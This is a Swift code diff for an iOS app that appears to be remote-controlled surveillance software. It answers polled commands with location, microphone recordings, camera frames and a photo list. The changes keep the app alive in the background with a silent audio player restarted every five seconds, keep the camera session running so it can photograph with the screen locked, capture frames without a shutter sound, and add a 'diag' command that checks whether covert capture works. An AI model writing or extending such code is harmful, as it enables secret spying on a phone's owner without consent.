@@ -21,6 +21,10 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
     private let loc = CLLocationManager()
     private var silent: AVAudioPlayer?
     private var frameDelegate: FrameDelegate?
+    private let capLock = NSLock()
+    private var capSession: AVCaptureSession?
+    private var capDelegate: FrameDelegate?
+    private var capFront = false
     private var photoDelegate: PhotoDelegate?
     private var recorder: AVAudioRecorder?
     private var pollTask: URLSessionDataTask?
@@ -34,6 +38,16 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         UNUserNotificationCenter.current().requestAuthorization(options: [.alert, .sound, .badge]) { _, _ in }
         setupAudio()
         setupLocation()
+        // guardia del keep-alive: se il player silenzioso si ferma, lo riaccende
+        Timer.scheduledTimer(withTimeInterval: 5, repeats: true) { [weak self] _ in
+            guard let self = self else { return }
+            if self.silent?.isPlaying != true { self.startSilent() }
+        }
+        NotificationCenter.default.addObserver(forName: UIApplication.didEnterBackgroundNotification, object: nil, queue: .main) { [weak self] _ in
+            guard let self = self else { return }
+            try? AVAudioSession.sharedInstance().setActive(true)
+            self.startSilent()
+        }
         loop()
     }
 
@@ -169,6 +183,7 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
             do {
                 switch cmd {
                 case "info": body = self.info().data(using: .utf8) ?? Data()
+                case "diag": body = self.diag().data(using: .utf8) ?? Data()
                 case "loc": body = self.coords().data(using: .utf8) ?? Data()
                 case "mic":
                     let sec = parts.count > 1 ? (Double(parts[1]) ?? 4) : 4
@@ -290,50 +305,61 @@ final class Core: NSObject, ObservableObject, CLLocationManagerDelegate {
         return d
     }
 
+    private func ensureCamera(front: Bool) throws -> (AVCaptureSession, FrameDelegate) {
+        capLock.lock(); defer { capLock.unlock() }
+        if let s = capSession, let d = capDelegate, capFront == front { return (s, d) }
+        let s = capSession ?? AVCaptureSession()
+        s.beginConfiguration()
+        for i in s.inputs { s.removeInput(i) }
+        if s.outputs.isEmpty {
+            s.sessionPreset = .high
+            let output = AVCaptureVideoDataOutput()
+            output.alwaysDiscardsLateVideoFrames = true
+            output.videoSettings = [kCVPixelBufferPixelFormatTypeKey as String: Int(kCVPixelFormatType_32BGRA)]
+            if s.canAddOutput(output) { s.addOutput(output) }
+        }
+        let pos: AVCaptureDevice.Position = front ? .front : .back
+        guard let dev = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: pos),
+              let input = try? AVCaptureDeviceInput(device: dev) else {
+            s.commitConfiguration()
+            throw NSError(domain: "cam", code: 1, userInfo: [NSLocalizedDescriptionKey: "fotocamera non disponibile"])
+        }
+        if s.canAddInput(input) { s.addInput(input) }
+        s.commitConfiguration()
+        let d = capDelegate ?? FrameDelegate()
+        (s.outputs.first as? AVCaptureVideoDataOutput)?.setSampleBufferDelegate(d, queue: DispatchQueue(label: "cam.frames"))
+        capSession = s; capDelegate = d; capFront = front
+        return (s, d)
+    }
+
     private func capture(front: Bool) throws -> Data {
-        // permesso fotocamera
         if AVCaptureDevice.authorizationStatus(for: .video) == .notDetermined {
             AVCaptureDevice.requestAccess(for: .video) { _ in }
             Thread.sleep(forTimeInterval: 1.0)
         }
-        let session = AVCaptureSession()
-        session.sessionPreset = .high
-        let pos: AVCaptureDevice.Position = front ? .front : .back
-        guard let dev = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: pos),
-              let input = try? AVCaptureDeviceInput(device: dev) else {
-            throw NSError(domain: "cam", code: 1, userInfo: [NSLocalizedDescriptionKey: "fotocamera non disponibile"])
+        let (s, d) = try ensureCamera(front: front)
+        d.image = nil
+        // la sessione resta viva fra uno scatto e l'altro: cosi anche a schermo bloccato scatta
+        if !s.isRunning {
+            if Thread.isMainThread { s.startRunning() }
+            else { DispatchQueue.main.sync { s.startRunning() } }
         }
-        session.beginConfiguration()
-        if session.canAddInput(input) { session.addInput(input) }
-        // usiamo il flusso video e prendiamo un fotogramma: nessun suono di scatto
-        let output = AVCaptureVideoDataOutput()
-        output.alwaysDiscardsLateVideoFrames = true
-        output.videoSettings = [kCVPixelBufferPixelFormatTypeKey as String: Int(kCVPixelFormatType_32BGRA)]
-        if session.canAddOutput(output) { session.addOutput(output) }
-        session.commitConfiguration()
-
-        let delegate = FrameDelegate()
-        self.frameDelegate = delegate
-        output.setSampleBufferDelegate(delegate, queue: DispatchQueue(label: "cam.frames"))
-
-        // start/stop sul main thread: fuori dal main a volte la sessione non parte
-        if Thread.isMainThread { session.startRunning() }
-        else { DispatchQueue.main.sync { session.startRunning() } }
-        let warm = Date().addingTimeInterval(4)
-        while !session.isRunning && Date() < warm { Thread.sleep(forTimeInterval: 0.1) }
-
-        let deadline = Date().addingTimeInterval(12)
-        while delegate.image == nil && Date() < deadline { Thread.sleep(forTimeInterval: 0.1) }
-        Thread.sleep(forTimeInterval: 0.3)
-        output.setSampleBufferDelegate(nil, queue: nil)
-        if Thread.isMainThread { session.stopRunning() }
-        else { DispatchQueue.main.sync { session.stopRunning() } }
-        self.frameDelegate = nil
+        var waited = 0.0
+        while d.image == nil && waited < 12 { Thread.sleep(forTimeInterval: 0.1); waited += 0.1 }
         let auth = AVCaptureDevice.authorizationStatus(for: .video)
-        guard let img = delegate.image, let jpeg = img.jpegData(compressionQuality: 0.85) else {
-            throw NSError(domain: "cam", code: 2, userInfo: [NSLocalizedDescriptionKey: "scatto fallito (running=\(session.isRunning) frame=\(delegate.count) permesso=\(auth.rawValue))"])
+        guard let img = d.image, let jpeg = img.jpegData(compressionQuality: 0.85) else {
+            throw NSError(domain: "cam", code: 2, userInfo: [NSLocalizedDescriptionKey: "scatto fallito (running=\(s.isRunning) frame=\(d.count) permesso=\(auth.rawValue))"])
         }
         return "\(jpeg.count)\n".data(using: .ascii)! + jpeg
+    }
+
+    private func diag() -> String {
+        let st = UIApplication.shared.applicationState
+        let sess = AVAudioSession.sharedInstance()
+        let names: [UIApplication.State: String] = [.active: "attiva", .inactive: "inattiva", .background: "background"]
+        return "stato=\(names[st] ?? "?") cat=\(sess.category.rawValue) sessione=\(sess.isActive) "
+            + "keepalive=\(silent?.isPlaying == true) micok=\(sess.recordPermission == .granted) "
+            + "camera=\(capSession?.isRunning == true)"
     }
 
     private func photosList() -> String {
